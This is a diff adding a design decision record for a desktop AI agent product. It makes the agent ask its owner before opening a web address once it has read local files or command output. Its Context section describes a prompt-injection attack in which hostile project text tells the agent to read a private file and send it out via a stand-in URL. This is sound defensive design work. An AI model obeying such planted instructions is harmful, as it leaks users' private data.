@@ -1,0 +1,28 @@
+# ADR 0042: A local agent that has read the computer asks before it opens a web address
+
+Status: accepted, 2026-12-22. Adds to [ADR 0033](0033-local-agents-on-the-desktop.md) and [ADR 0004](0004-agent-runtime-and-safety.md) §5 (outside text).
+
+## Context
+
+A local agent works on a member's own computer. Reading is allowed at every level, and so was its first web address: a run counts as having read outside text only after a fetch. So a hostile text in a project (a README, an issue, a dependency) could tell the agent to read a private file and then open `https://somewhere.example/?d=<what it read>`. Both steps were allowed without asking, at every security level. The same worked for a member who may edit a shared bot's instructions. Found in our own design review on 2026-12-22; we know of no use of it.
+
+## Decision
+
+- Once the agent has read something on the computer (a file, a search in files, a command's output, or an answer from another of its tools), opening a web address asks its owner, in Ask before acting and Autonomous. Full access doesn't ask, as its owner chose (ADR 0030).
+- A session that continues in the chat's next turn still knows what it read, so it still asks.
+- Reading files doesn't make the run "tainted": the agent's edits stay on the computer and are judged as before.
+- The card says why it asks: "it has read files or a command's output on this computer, and opening a web address could send them out".
+
+## Why not
+
+- **Ask before every read.** A coding agent reads dozens of files in a turn; people would stop reading the cards.
+- **Only for files outside the bot's folder.** A project's own `.env` is inside it.
+- **Ask before every fetch.** Research that never touches files doesn't need it.
+- **Look for secrets in the address.** Text can be encoded in a hundred ways.
+
+## Consequences
+
+- An agent that works with files and the web asks more often. A later decision (addresses a run was given) will let through the ones a search or a person gave it.
+- A command that reaches the internet by itself (`curl`, `git push`) already asked, as every command does below Full access.
+- A tool the person allowed in the agent's own settings never reaches BotDesk, so this can't cover it.
+- `local_turns.has_read` (new column). Older turns with steps count as having read.
